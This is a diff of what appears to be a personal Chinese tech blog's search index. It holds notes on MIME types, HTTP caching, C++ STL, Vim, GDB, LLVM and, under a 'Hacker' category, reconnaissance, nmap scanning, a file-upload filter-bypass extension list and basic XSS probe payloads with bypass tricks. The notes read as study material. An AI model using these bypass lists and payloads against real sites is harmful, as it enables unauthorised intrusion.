+.ra或.ram或.rm
+audio&#x2F;x-pn-realaudio
+RealAudio音乐文件
+
+
+.mpg或.mpeg或.mp3
+video&#x2F;mpeg
+MPEG文件
+
+
+.avi
+video&#x2F;x-msvideo
+AVI文件
+
+
+.gz
+application&#x2F;x-gzip
+GZIP文件
+
+
+.tar
+application&#x2F;x-tar
+TAR文件
+
+
+.exe
+application&#x2F;octet-stream
+下载文件类型
+
+
+.rmvb
+video&#x2F;vnd.rn-realvideo
+在线播放
+
+
+.txt
+text&#x2F;plain
+普通文本
+
+
+.mrp
+application&#x2F;octet-stream
+MRP文件（国内普遍的手机）
+
+
+.ipa
+application&#x2F;iphone-package-archive
+IPA文件(IPHONE)
+
+
+.deb
+application&#x2F;x-debian-package-archive
+DED文件(IPHONE)
+
+
+.apk
+application&#x2F;vnd.android.package-archive
+APK文件(安卓系统)
+
+
+.cab
+application&#x2F;vnd.cab-com-archive
+CAB文件(Windows Mobile)
+
+
+.xap
+application&#x2F;x-silverlight-app
+XAP文件(Windows Phone 7)
+
+
+.sis
+application&#x2F;vnd.symbian.install-archive
+SIS文件(symbian平台)
+
+
+.jar
+application&#x2F;java-archive
+JAR文件(
+
+
+.jad
+text&#x2F;vnd.sun.j2me.app-descriptor
+JAD文件(
+
+
+.sisx
+application&#x2F;vnd.symbian.epoc&#x2F;x-sisx-app
+SISX文件(symbian平
+
+
+常见的文件注入漏洞后缀.php|.php5|.php4|.php3|.php2|php1|.html|.htm|.phtml|.pHp|.pHp5|.pHp4|.pHp3|.pHp2|pHp1|.Html|.Htm|.pHtml|.jsp|.jspa|.jspx|.jsw|.jsv|.jspf|.jtml|.jSp|.jSpx|.jSpa|.jSw|.jSv|.jSpf|.jHtml|.asp|.aspx|.asa|.asax|.ascx|.ashx|.asmx|.cer|.aSp|.aSpx|.aSa|.aSax|.aScx|.aShx|.aSmx|.cEr|.sWf|.swf|.htaccess
 ]]></content>
       <categories>
-        <category>Notes</category>
+        <category>Hacker</category>
       </categories>
-      <tags>
-        <tag>math</tag>
-      </tags>
   </entry>
   <entry>
     <title>HTTP头</title>
@@ -1812,6 +1693,421 @@ Value.def is used the same way with HANDLE_VALUE(Name) → Value::Name##Val.
     <content><![CDATA[ If-Modified-Since：记录页面的最后修改时间。当客户端访问页面时，服务器会将页面最后修改时间通过 Last-Modified 标识由服务器发往客户端，客户端记录修改时间，再次请求本地存在的cache页面时，客户端会通过 If-Modified-Since 头将先前服务器端发过来的最后修改时间戳发送回去，服务器端通过这个时间戳判断客户端的页面是否是最新的，如果不是最新的，则返回新的内容，如果是最新的，则 返回 304 告诉客户端其本地 cache 的页面是最新的，于是客户端就可以直接从本地加载页面了，这样在网络上传输的数据就会大大减少，同时也减轻了服务器的负担。
 [Cache-Control max-age&#x3D;0]：Cache-Control no-cache — 强制每次请求直接发送给源服务器，而不经过本地缓存版本的校验。这对于需要确认认证应用很有用（可以和public结合使用），或者严格要求使用最新数据 的应用（不惜牺牲使用缓存的所有好处）
 Pragma 当”no-cache”出现在请求消息中时，应用程序应当向原始服务器推送此请求，即使它已经在上次请求时已经缓存了一份拷贝。这样将保证客户端能接收到最权威的回应。它也用来在客户端发现其缓存中拷贝不可用或过期时，对拷贝进行强制刷新。cache-controlmax-age&gt;0 时 直接从游览器缓存中 提取max-age&lt;&#x3D;0 时 向server 发送http 请求确认 ,该资源是否有修改有的话 返回200 ,无的话 返回304.
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>信息搜集</title>
+    <url>/2021/08/06/20469/</url>
+    <content><![CDATA[whois信息
+子域名收集
+端口信息收集
+旁站、C段查询
+目录扫描
+CMS指纹识别
+网站架构
+整站分析：服务器系统类型、网站容器（Apache、NGINX、IIS、Tomcat）、脚本类型（jsp、asp、php）、数据库类型（mysql、Oracle、access）
+地理位置查询
+常用工具：
+地理位置查询：
+IP查询_专业精准的IP库服务商_IPIP
+whois：
+kali下的whois
+https://www.chinaz.com/
+站长之家http://whois.chinaz.com/
+域名注册人收集：
+https://www.chinaz.com/
+子域名爆破：
+https://www.zoomeye.org/钟馗之眼
+https://chaziyu.com/查子域
+域名挖掘机Layer
+子域名枚举https://github.com/lijiejie/subDomainsBrute
+https://www.52pojie.cn/forum.php?mod=viewthread&tid=894555&highlight=%D7%D3%D3%F2%C3%FB
+ssl证书查询：
+https://censys.io/certificates?q=
+历史dns解析查询：（最晚真实解析可能为ip地址）
+https://x.threatbook.cn/
+https://securitytrails.com/
+备案信息查询：
+https://icplishi.com/
+https://www.ip138.com/
+https://beian.miit.gov.cn/#/Integrated/index
+查端口：
+www.scanport.com
+https://scan.top15.cn/web/portscan
+nmap端口扫描
+御剑
+指纹：
+https://scan.top15.cn/web/
+kali下的whatweb
+知道创宇https://www.zoomeye.org/
+云悉（没有邀请码）https://www.yunsee.cn/
+x社区https://x.threatbook.cn/
+旁站：
+https://scan.top15.cn/web/webside
+https://www.ip138.com/
+Google hacking： site:www.baidu.com inurl:后台
+intitle:表示搜索在网页标题中出现第一个关键词的网页。
+inurl:返回网页链接中包含的第一个关键字的网页。
+intext:返回网页文本中出现关键字的网页。
+site：某个特定的网站中搜索。
+filetype:搜索特定拓展名的文件(.doc .pdf .txt)
+插件：
+Whatruns
+wappalyzer
+cms识别：
+御剑
+BugScanner : http://whatweb.bugscaner.com/look/
+云悉指纹 : yunsee.cn-2.0
+WhatWeb : https://whatweb.net
+whois信息子域名收集
+端口信息收集
+旁站、C段查询
+目录扫描
+CMS指纹识别
+网站架构
+整站分析：服务器系统类型、网站容器（Apache、NGINX、IIS、Tomcat）、脚本类型（jsp、asp、php）、数据库类型（mysql、Oracle、access）
+地理位置查询
+常用工具：
+地理位置查询：
+IP查询_专业精准的IP库服务商_IPIP
+whois：
+kali下的whois
+https://www.chinaz.com/
+站长之家http://whois.chinaz.com/
+域名注册人收集：
+https://www.chinaz.com/
+子域名爆破：
+https://www.zoomeye.org/钟馗之眼
+https://chaziyu.com/查子域
+域名挖掘机Layer
+子域名枚举https://github.com/lijiejie/subDomainsBrute
+https://www.52pojie.cn/forum.php?mod=viewthread&tid=894555&highlight=%D7%D3%D3%F2%C3%FB
+ssl证书查询：
+https://censys.io/certificates?q=
+历史dns解析查询：（最晚真实解析可能为ip地址）
+https://x.threatbook.cn/
+https://securitytrails.com/
+备案信息查询：
+https://icplishi.com/
+https://www.ip138.com/
+https://beian.miit.gov.cn/#/Integrated/index
+查端口：
+www.scanport.com
+https://scan.top15.cn/web/portscan
+nmap端口扫描
+御剑
+指纹：
+https://scan.top15.cn/web/
+kali下的whatweb
+知道创宇https://www.zoomeye.org/
+云悉（没有邀请码）https://www.yunsee.cn/
+x社区https://x.threatbook.cn/
+旁站：
+https://scan.top15.cn/web/webside
+https://www.ip138.com/
+Google hacking： site:www.baidu.com inurl:后台
+intitle:表示搜索在网页标题中出现第一个关键词的网页。
+inurl:返回网页链接中包含的第一个关键字的网页。
+intext:返回网页文本中出现关键字的网页。
+site：某个特定的网站中搜索。
+filetype:搜索特定拓展名的文件(.doc .pdf .txt)
+插件：
+Whatruns
+wappalyzer
+cms识别：
+御剑
+BugScanner : http://whatweb.bugscaner.com/look/
+云悉指纹 : yunsee.cn-2.0
+WhatWeb : https://whatweb.net
+数据库类型（Mysql&#x2F;Oracle&#x2F;Accees&#x2F;Mqlserver)根据网页编程语言去判断
+ASP和.NET：Microsoft SQL Server
+PHP：MySQL、PostgreSQL
+Java：Oracle、MySQL)数据库类型（Mysql&#x2F;Oracle&#x2F;Accees&#x2F;Mqlserver)
+根据网页编程语言去判断
+ASP和.NET：Microsoft SQL Server
+PHP：MySQL、PostgreSQL
+Java：Oracle、MySQL
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>C++_STL</title>
+    <url>/2025/01/17/25010/</url>
+    <content><![CDATA[vector动态数组vector vc 
+vc.back()  返回最后一个元素
+vc.front(） 第一个元素
+swap()	交换两个Vector。
+push_back()	在Vector最后添加一个元素。
+pop_back()	它从向量中删除最后一个元素。
+empty()	判断Vector是否为空（返回true时为空）
+insert()	它将在指定位置插入新元素va.insert(va.begin()+1,1,4); 
+erase()	删除指定的元素
+resize()	它修改向量的大小。
+clear()	它从向量中删除所有元素。
+size()	返回Vector元素数量的大小。
+capacity()	返回vector所能容纳的元素数量(在不重新分配内存的情况下）
+assign()	它将新值分配给向量。
+operator&#x3D;()	它将新值分配给向量容器。
+operator	它访问指定的元素。
+end()	返回最末元素的迭代器(实指向最末元素的下一个位置)
+emplace()	它将在位置pos之前插入一个新元素。
+emplace_back()	它在末尾插入一个新元素。
+rend()	它指向向量的第一个元素之前的元素。
+rbegin()	它指向向量的最后一个元素。
+begin()	返回第一个元素的迭代器。
+max_size()	返回Vector所能容纳元素的最大数量（上限）。
+cend()	它指向量中的last-last-element。
+cbegin()	它指向量的第一个元素。
+crbegin()	它指的是向量的最后一个字符。
+crend()	它指的是向量的第一个元素之前的元素。
+data()	它将向量的数据写入数组。
+shrink_to_fit()	它减少了容量并使它等于向量的大小。
+stack 栈s.push(ele)	元素ele入栈，增加元素 
+s.pop()	移除栈顶元素
+s.top()	取得栈顶元素（但不删除）
+s.empty()	检测栈内是否为空，空为真 
+s.size()	返回栈内元素的个数
+queue 队列q.front()	返回队首元素
+q.back()	返回队尾元素 
+q.push(element)	尾部添加一个元素element 进队
+q.pop()	删除第一个元素 出队 
+q.size()	返回队列中元素个数，返回值类型unsigned int 
+q.empty()	判断是否为空，队列为空，返回true 
+deque双端队列#include
+deque dq;
+push_back(x)&#x2F;push_front(x)	把x插入队尾后&#x2F;队首
+back()&#x2F;front()	返回队尾 &#x2F; 队首元素
+pop_back() &#x2F; pop_front()	删除队尾 &#x2F; 队首元素 
+erase(iterator it)	删除双端队列中的某一个元素
+erase(iterator first,iterator last) 删除双端队列(first,last)的元素
+empty()	判断deque是否空
+size()	返回deque的元素数量 
+clear()	清空deque
+sort(q.begin(), q.end())  从小到大
+map影射std::map&lt;int,int&gt;::iterator it&#x3D;a.begin(); 迭代器
+myMap.insert(std::pair&lt;int, std::string&gt;(1, “one”));myMap.insert(std::make_pair(2, “two”));myMap[3] &#x3D; “three”; &#x2F;&#x2F; 使用索引操作符插入
+std::cout &lt;&lt; myMap[1] &lt;&lt; std::endl; &#x2F;&#x2F; 输出 “one”
+遍历 
+for (const auto &amp;pair : myMap) {    std::cout &lt;&lt; pair.first &lt;&lt; “: “ &lt;&lt; pair.second &lt;&lt; std::endl; }
+查找
+auto it &#x3D; myMap.find(2); if (it !&#x3D; myMap.end()) {    std::cout &lt;&lt; “Found: “ &lt;&lt; it-&gt;second &lt;&lt; std::endl; } else {    std::cout &lt;&lt; “Not found” &lt;&lt; std::endl; }
+删除
+myMap.erase(1); &#x2F;&#x2F; 删除键为1的元素
+算法accumulate	元素统计binary_search	二分查找copy	拷贝copy_backward	逆向拷贝copy_n	拷贝n个元素count	计数count_if	在特定条件下计数equal	判断两个区间相等与否ﬁll	填充元素ﬁll_n	填充元素n次ﬁnd	循环查找ﬁnd_if	循环查找符合特定条件元素ﬁnd_end	查找某个子序列的最后一次出现点ﬁnd_ﬁrst_of	查找某个元素首次出现点for_each	对区间内的每隔一元素实行某种操作is_heap	判断某区间是否为一个heapis_sorted	判断某区间是否已排序lexicographical_compare	以字典顺序进行比较max	获取最大值max_element	最大值所在位置merge	合并两个序列min	获取最小值min_element	最小值所在位置next_permutation	获取下一个排列组合pre_permutation	获取前一个排列组合partial_sort	局部排序partial_sum	局部求和partition	分割remove	删除某类元素remove_copy	删除某类元素并将结果拷贝到另一个容器中remove_if	有条件的删除某类元素replace	替换某类元素replace_if	有条件的替换reverse	反转序列sort	排序(不稳定)stable_partition	分割并保持元素的相对次序stable_sort	分割并保持相等元素的相对位置(稳定排序算法)unique	取出重复性元素make_heap	创建堆push_heap	堆插入pop_heap	堆删除sort_heap	堆排序
+迭代器&#x2F;&#x2F; vector中：typedef T* iterator;iterator begin();iterator end();find(v.beign(), v.end(), 5);
+&#x2F;&#x2F; list中typedef list_iterator&lt;T, T&amp;, T*&gt; iterator;iterator begin();iterator end();find(l.begin(), l.end(), 5);
+适配器template &lt; class T, class Container &#x3D; deque &gt;class stack { … };
+template &lt; class T, class Container &#x3D; deque &gt;class queue { … };
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Vim-Backup</title>
+    <url>/2025/01/26/25011/</url>
+    <content><![CDATA[VIM 
+q1 记录宏1 q停止记录
+ctrl+a 对数字进行加一操作。这里它会增加第二行中的数字
+ctrl+v 进入可视化块模式，允许用户选择一个文本块24l4jd$p
+​	24l4j 选择向右移动24次数，向下4行   kjhl
+​	d：删除（cut）高亮选中的块
+​	$：将光标移动到当前行的行尾。
+​	p：在光标位置之后粘贴之前删除的文本块
+vim .vimrc
+setlocal noswapfile “ 不要生成swap文件
+set bufhidden&#x3D;hide “ 当buffer被丢弃的时候隐藏它
+colorscheme evening “ 设定配色方案
+set number “ 显示行号
+set cursorline “ 突出显示当前行
+set ruler “ 打开状态栏标尺
+set shiftwidth&#x3D;2 “ 设定 &lt;&lt; 和 &gt;&gt; 命令移动时的宽度为 2
+set softtabstop&#x3D;2 “ 使得按退格键时可以一次删掉 2 个空格
+set tabstop&#x3D;2 “ 设定 tab 长度为 2
+set nobackup “ 覆盖文件时不备份
+set autochdir “ 自动切换当前目录为当前文件所在的目录
+set backupcopy&#x3D;yes “ 设置备份时的行为为覆盖
+set hlsearch “ 搜索时高亮显示被找到的文本
+set noerrorbells “ 关闭错误信息响铃
+set novisualbell “ 关闭使用可视响铃代替呼叫
+set t_vb&#x3D; “ 置空错误铃声的终端代码
+set matchtime&#x3D;2 “ 短暂跳转到匹配括号的时间
+set magic “ 设置魔术
+set smartindent “ 开启新行时使用智能自动缩进
+set backspace&#x3D;indent,eol,start “ 不设定在插入状态无法用退格键和 Delete 键删除回车符
+set cmdheight&#x3D;1 “ 设定命令行的行数为 1
+set laststatus&#x3D;2 “ 显示状态栏 (默认值为 1, 无法显示状态栏)
+set statusline&#x3D;\ %&lt;%F[%1*%M%*%n%R%H]%&#x3D;\ %y\ %0(%{&amp;fileformat}\ %{&amp;encoding}\ Ln\ %l,\ Col\ %c&#x2F;%L%) “ 设置在状态行显示的信息
+set foldenable “ 开始折叠
+set foldmethod&#x3D;syntax “ 设置语法折叠
+set foldcolumn&#x3D;0 “ 设置折叠区域的宽度
+setlocal foldlevel&#x3D;1 “ 设置折叠层数为 1
+nnoremap  @&#x3D;((foldclosed(line(‘.’)) &lt; 0) ? ‘zc’ : ‘zo’) “ 用空格键来开关折叠
+~&#x2F;.vim&#x2F;autoload&#x2F;它是一个非常重要的目录，尽管听起来比实际复杂。简而言之，它里面放置的是当你真正需要的时候才被自动加载运行的文件，而不是在vim启动时就加载。
+~&#x2F;.vim&#x2F;colors&#x2F;是用来存放vim配色方案的。
+~&#x2F;.vim&#x2F;plugin&#x2F;存放的是每次启动vim都会被运行一次的插件，也就是说只要你想在vim启动时就运行的插件就放在这个目录下。我们可以放从vim-plug官方下载下来的插件.vim
+~&#x2F;.vim&#x2F;syntax&#x2F;语法描述脚本。我们放有关文本（比如c语言）语法相关的插件
+~&#x2F;.vim&#x2F;doc&#x2F;为插件放置文档的地方。例如:help的时候可以用到。
+~&#x2F;.vim&#x2F;ftdetect&#x2F;中的文件同样也会在vim启动时就运行。有些时候可能没有这个目录。ftdetect代表的是“filetype detection（文件类型检测）”。此目录中的文件应该用自动命令（autocommands）来检测和设置文件的类型，除此之外并无其他。也就是说，它们只该有一两行而已。
+&#x2F;.vim&#x2F;ftplugin&#x2F;此目录中的文件有些不同。当vim给缓冲区的filetype设置一个值时，vim将会在&#x2F;.vim&#x2F;ftplugin&#x2F; 目录下来查找和filetype相同名字的文件。例如你运行set filetype&#x3D;derp这条命令后，vim将查找&#x2F;.vim&#x2F;ftplugin&#x2F;derp.vim此文件，如果存在就运行它。不仅如此，它还会运行ftplugin下相同名字的子目录中的所有文件，如&#x2F;.vim&#x2F;ftplugin&#x2F;derp&#x2F;这个文件夹下的文件都会被运行。每次启用时，应该为不同的文件类型设置局部缓冲选项，如果设置为全局缓冲选项的话，将会覆盖所有打开的缓冲区。
+~&#x2F;.vim&#x2F;indent&#x2F;这里面的文件和ftplugin中的很像，它们也是根据它们的名字来加载的。它放置了相关文件类型的缩进。例如python应该怎么缩进，java应该怎么缩进等等。其实放在ftplugin中也可以，但单独列出来只是为了方便文件管理和理解。
+~&#x2F;.vim&#x2F;compiler&#x2F;和indent很像，它放的是相应文件类型应该如何编译的选项。
+&#x2F;.vim&#x2F;after&#x2F;这里面的文件也会在vim每次启动的时候加载，不过是等待&#x2F;.vim&#x2F;plugin&#x2F;加载完成之后才加载after里的内容，所以叫做after。
+~&#x2F;.vim&#x2F;spell&#x2F;拼写检查脚本。
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>GDB</title>
+    <url>/2025/02/01/25012/</url>
+    <content><![CDATA[find . -name “*.[ch]” | xargs grep “#include” | sort | uniq 
+gdb 
+l(list) 行号&#x2F;函数名 —— 显示对应的code，每次10行
+r(run) —— F5【无断点直接运行、有断点从第一个断点处开始运行】
+b(breakpoint) + 行号 —— 在那一行打断点
+b 源文件：函数名 —— 在该函数的第一行打上断点
+b 源文件：行号 —— 在该源文件中的这行加上一个断点
+info b —— 查看断点的信息 num编号 type类型 disp转态 address 地址 what 函数行
+breakpoint already hit 1 time【此断点被命中一次】
+d(delete) + 当前要删除断点的编号 —— 删除一个断点【不可以d + 行号】
+若当前没有跳出过gdb，则断点的编号会持续累加
+d   breakpoints —— 删除所有的断点
+disable b(breakpoints) —— 使所有断点无效【默认缺省】
+enable b(breakpoints) —— 使所有断点有效【默认缺省】
+disable b(breakpoint)   编号 —— 使一个断点无效【禁用断点】
+enable b(breakpoint)   编号 —— 使一个断点有效【开启断点】
+相当于VS中的空断点
+enable breakpount —— 使一个断点有效【开启断电】
+n(next) —— 逐过程（即将执行）【相当于F10，为了查找是哪个函数出错了】
+s(step) —— 逐语句【相当于F11，】
+bt —— 看到底层函数调用的过程【函数压栈】
+set var —— 修改变量的值
+p(print) 变量名 —— 打印变量值
+display —— 标记跟踪 display i 每次n查看【变量&#x2F;结构体…】
+undisplay + 变量名编号 —— 取消对先前设置的那些变量的跟踪
+排查问题三剑客
+until + 行号 —— 进行指定位置跳转，执行完区间代码
+finish —— 在一个函数内部，执行到当前函数返回，然后停下来等待命令
+c(continue) —— 从一个断点处，直接运行至下一个断点处【VS下不断按F5】
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>LLVM</title>
+    <url>/2025/02/04/25013/</url>
+    <content><![CDATA[
+前端（Front-End）：处理高级语言（如 C&#x2F;C++&#x2F;Obj-C）的编译，生成中间表示（IR）
+优化器（Optimizer）：对中间表示进行优化，提高代码执行效率
+后端（Back-End）：将优化后的中间表示转换为目标平台的机器码
+
+当用户编写的 C&#x2F;C++&#x2F;Obj-C 代码输入到 Clang 前端时，Clang 会执行以下步骤：
+
+词法分析（Lexical Analysis）：将源代码转换为标记（tokens）
+语法分析（Syntax Analysis）：将标记转换为抽象语法树（AST）
+语义分析（Semantic Analysis）：检查语义正确性，生成中间表示（IR）
+
+生成的抽象语法树（AST）通过进一步处理，转换为 LLVM 的中间表示（IR）这个中间表示是一种平台无关的低级编程语言，用于连接前端和后端
+在前端，Clang 将高级语言代码转换为为 LLVM 的中间表示（IR）
+LLVM 的优化器
+Analysis pass
+Transform pass
+作用：
+
+常量折叠（Constant Folding）：将编译时已知的常量表达式直接计算并替换。
+循环优化（Loop Optimizations）：如循环展开、循环交换等，以提高循环执行效率。
+死代码消除（Dead Code Elimination）：移除不必要的代码，提高执行效率。 经过优化后的 IR 是一个更高效的中间表示，准备好进行后续的代码生成。
+
+LLVM 后端
+
+指令选择（Instruction Selection）：将 IR 转换为目标架构的汇编指令
+寄存器分配（Register Allocation）：为指令分配合适的寄存器
+指令调度（Instruction Scheduling）：优化指令执行顺序，以提高指令流水线的效率
+代码布局（Code Layout）：调整代码的排列顺序，以适应目标硬件的执行特性
+代码生成（Code Generation）：生成目标平台的汇编代码和最终的机器码。 最终，LLVM 后端输出目标平台的可执行文件
+
+]]></content>
+      <categories>
+        <category>Compiler</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>三种XSS</title>
+    <url>/2021/08/05/25117/</url>
+    <content><![CDATA[存储型：攻击者在页面上插入XSS代码，服务端将数据存入数据库，当用户访问到存在XSS漏洞的页面时，服务端从数据库中取出数据展示到页面上，导致XSS代码执行，达到攻击效果。
+反射型：攻击者在URL中插入XSS代码，服务端将URL中的XSS代码输出到页面上，攻击者将带有XSS代码的URL发送给用户，用户打开后受到XSS攻击。
+dom：攻击者在URL中插入XSS代码，前端页面直接从URL中获取XSS代码并且输出到页面，导致XSS代码的执行，攻击者将带有XSS代码的URL发送给用户，用户打开后受到XSS攻击。
+alert("trick or treat！")
+/**&lt;script&gt;alert(1)&lt;/script&gt; &quot;&gt;&lt;a href=&quot;javascript:alert(1)&quot;&gt;alert&lt;/a&gt; &lt;&quot;
+大小写
+双写
+编码
+修改type&#x3D;”hidden”为button
+鼠标事件（onclick&#x3D;alert(1))
+浅谈XSS攻击的那些事（附常用绕过姿势） - 知乎 (zhihu.com)
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>kali主机探测</title>
+    <url>/2021/09/13/25661/</url>
+    <content><![CDATA[ping：
+ping -c 5 s 2000 192.168.1.3 发送五个大小为2000字节的数据包（ICMP echo请求）
+arping -c 5 192.168.1.3 只能本地局域网内运行，无法跨路由器和网关，用于测试是否在线
+fping用于同时向多个主机发送ping请求，通过监视目标主机的回复来判断是否可用
+fping将尝试向每个目标发送三个ICMP echo包，如果目标不响应则判断为不可达
+nbtscan可用于通过扫描ip地址获取目标netbios名字信息的工具，生成包含主机ip，netbios计算机名，可用服务，登录用户名和mac地址的报告
+-hv查看运行服务
+系统识别：
+p0f：
+p0f -o &#x2F;root&#x2F;p0f.log 把登录信息保存在root&#x2F;p0f.log下
+xprobe2是一个主动的系统识别工具，通过模糊签名匹配，可能性猜测，签名数据库来识别操作系统，终端下输入xprobe2探测目标主机操作系统类型
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Nmap笔记</title>
+    <url>/2021/02/07/36723/</url>
+    <content><![CDATA[nmap是一款开源、免费的网络探测、安全审计的工具。
+nmap扫描原理：首先判断nmap输入的命令行中是否包含域名，如果包含需要利用DNS服务器进行域名解析，然后发送ICMP Echo Request来探测主机存活性，根据返回的数据表来得到机器信息
+使用指定dns服务器: –dns-servers 8.8.8.8 www.baidu.com
+对于已知主机存活或者防火墙的机器，可以使用-Pn参数停止之前的ICMP请求打到不触发防火墙安全机制
+端口状态:
+open表示端口处于开放状态
+closed 表示端口处于关闭状态;Filterd 表示端口处于过滤无法收到返回的probe状态;
+UnFilterd 表示端口收到返回的probe，但是无法确认;-
+opend&#x2F;UnFilterd 表示端口处于开放或者是过滤状态;
+closed&#x2F;UnFilterd 表示端口处于关闭或著未过滤状态。
+-h：查看自带的帮助信息
+nmap参数设置:nmap
+扫描单个目标机器
+扫端口：nmap 192.168.1.1
+tcp全扫描，与目标进行三次握手：nmap -sT 192.168.1.3
+使用syn扫描（半开连接） nmap -sS 192.168.1.3 nmap发送syn包后等待回应，如果接受sys&#x2F;ack包说明端口开放，如果收到rst包说明关闭，如果没有回应或者回应icmp不可达错误消息，说明端口被过滤
+扫描多个目标nmap 192.168.1.1 182.168.1.2 nmap 192.168.1.1-100
+扫描机器的系统和网络版本信息nmap -v -A 192.168.1.254
+如果扫描ipv6只需要加-6即可
+局域网内活跃信息（不进行主机发现）nmap -sn 192.168.1.1-254
+进行全面的扫描 nmap -T4 -A -v（T4表示时间级别配置4级）
+端口扫描nmap -sS （半开放扫描，不建立完整的tcp连接，使用tcp syn方式）
+-sT(较慢，建立完整tcp连接)
+-sA(检查防火墙的响应，确定防火墙是否屏蔽某个端口) -sU(判断udp端口的情况)
+-p扫描指定端口 -F快速模式，默认扫描top100的端口
+-sN -p 21,22,80,1433,3389 192.168.1.3 NULL扫描，不会设置任何控制位，-p指对特定端口进行扫描
+-sV 192.168.1.3探测服务版本
+-sN -p 21,22,80,1433,3306,3389 192.168.1.3 -oX dk.html参数-oX在当前目录下生成dk.html文件用于保存扫描信息
 ]]></content>
       <categories>
         <category>Hacker</category>
@@ -2154,296 +2450,24 @@ cron
       </categories>
   </entry>
   <entry>
-    <title>C++_STL</title>
-    <url>/2025/01/17/25010/</url>
-    <content><![CDATA[vector动态数组vector vc 
-vc.back()  返回最后一个元素
-vc.front(） 第一个元素
-swap()	交换两个Vector。
-push_back()	在Vector最后添加一个元素。
-pop_back()	它从向量中删除最后一个元素。
-empty()	判断Vector是否为空（返回true时为空）
-insert()	它将在指定位置插入新元素va.insert(va.begin()+1,1,4); 
-erase()	删除指定的元素
-resize()	它修改向量的大小。
-clear()	它从向量中删除所有元素。
-size()	返回Vector元素数量的大小。
-capacity()	返回vector所能容纳的元素数量(在不重新分配内存的情况下）
-assign()	它将新值分配给向量。
-operator&#x3D;()	它将新值分配给向量容器。
-operator	它访问指定的元素。
-end()	返回最末元素的迭代器(实指向最末元素的下一个位置)
-emplace()	它将在位置pos之前插入一个新元素。
-emplace_back()	它在末尾插入一个新元素。
-rend()	它指向向量的第一个元素之前的元素。
-rbegin()	它指向向量的最后一个元素。
-begin()	返回第一个元素的迭代器。
-max_size()	返回Vector所能容纳元素的最大数量（上限）。
-cend()	它指向量中的last-last-element。
-cbegin()	它指向量的第一个元素。
-crbegin()	它指的是向量的最后一个字符。
-crend()	它指的是向量的第一个元素之前的元素。
-data()	它将向量的数据写入数组。
-shrink_to_fit()	它减少了容量并使它等于向量的大小。
-stack 栈s.push(ele)	元素ele入栈，增加元素 
-s.pop()	移除栈顶元素
-s.top()	取得栈顶元素（但不删除）
-s.empty()	检测栈内是否为空，空为真 
-s.size()	返回栈内元素的个数
-queue 队列q.front()	返回队首元素
-q.back()	返回队尾元素 
-q.push(element)	尾部添加一个元素element 进队
-q.pop()	删除第一个元素 出队 
-q.size()	返回队列中元素个数，返回值类型unsigned int 
-q.empty()	判断是否为空，队列为空，返回true 
-deque双端队列#include
-deque dq;
-push_back(x)&#x2F;push_front(x)	把x插入队尾后&#x2F;队首
-back()&#x2F;front()	返回队尾 &#x2F; 队首元素
-pop_back() &#x2F; pop_front()	删除队尾 &#x2F; 队首元素 
-erase(iterator it)	删除双端队列中的某一个元素
-erase(iterator first,iterator last) 删除双端队列(first,last)的元素
-empty()	判断deque是否空
-size()	返回deque的元素数量 
-clear()	清空deque
-sort(q.begin(), q.end())  从小到大
-map影射std::map&lt;int,int&gt;::iterator it&#x3D;a.begin(); 迭代器
-myMap.insert(std::pair&lt;int, std::string&gt;(1, “one”));myMap.insert(std::make_pair(2, “two”));myMap[3] &#x3D; “three”; &#x2F;&#x2F; 使用索引操作符插入
-std::cout &lt;&lt; myMap[1] &lt;&lt; std::endl; &#x2F;&#x2F; 输出 “one”
-遍历 
-for (const auto &amp;pair : myMap) {    std::cout &lt;&lt; pair.first &lt;&lt; “: “ &lt;&lt; pair.second &lt;&lt; std::endl; }
-查找
-auto it &#x3D; myMap.find(2); if (it !&#x3D; myMap.end()) {    std::cout &lt;&lt; “Found: “ &lt;&lt; it-&gt;second &lt;&lt; std::endl; } else {    std::cout &lt;&lt; “Not found” &lt;&lt; std::endl; }
-删除
-myMap.erase(1); &#x2F;&#x2F; 删除键为1的元素
-算法accumulate	元素统计binary_search	二分查找copy	拷贝copy_backward	逆向拷贝copy_n	拷贝n个元素count	计数count_if	在特定条件下计数equal	判断两个区间相等与否ﬁll	填充元素ﬁll_n	填充元素n次ﬁnd	循环查找ﬁnd_if	循环查找符合特定条件元素ﬁnd_end	查找某个子序列的最后一次出现点ﬁnd_ﬁrst_of	查找某个元素首次出现点for_each	对区间内的每隔一元素实行某种操作is_heap	判断某区间是否为一个heapis_sorted	判断某区间是否已排序lexicographical_compare	以字典顺序进行比较max	获取最大值max_element	最大值所在位置merge	合并两个序列min	获取最小值min_element	最小值所在位置next_permutation	获取下一个排列组合pre_permutation	获取前一个排列组合partial_sort	局部排序partial_sum	局部求和partition	分割remove	删除某类元素remove_copy	删除某类元素并将结果拷贝到另一个容器中remove_if	有条件的删除某类元素replace	替换某类元素replace_if	有条件的替换reverse	反转序列sort	排序(不稳定)stable_partition	分割并保持元素的相对次序stable_sort	分割并保持相等元素的相对位置(稳定排序算法)unique	取出重复性元素make_heap	创建堆push_heap	堆插入pop_heap	堆删除sort_heap	堆排序
-迭代器&#x2F;&#x2F; vector中：typedef T* iterator;iterator begin();iterator end();find(v.beign(), v.end(), 5);
-&#x2F;&#x2F; list中typedef list_iterator&lt;T, T&amp;, T*&gt; iterator;iterator begin();iterator end();find(l.begin(), l.end(), 5);
-适配器template &lt; class T, class Container &#x3D; deque &gt;class stack { … };
-template &lt; class T, class Container &#x3D; deque &gt;class queue { … };
-]]></content>
-      <categories>
-        <category>Computer</category>
-      </categories>
-  </entry>
-  <entry>
-    <title>Vim-Backup</title>
-    <url>/2025/01/26/25011/</url>
-    <content><![CDATA[VIM 
-q1 记录宏1 q停止记录
-ctrl+a 对数字进行加一操作。这里它会增加第二行中的数字
-ctrl+v 进入可视化块模式，允许用户选择一个文本块24l4jd$p
-​	24l4j 选择向右移动24次数，向下4行   kjhl
-​	d：删除（cut）高亮选中的块
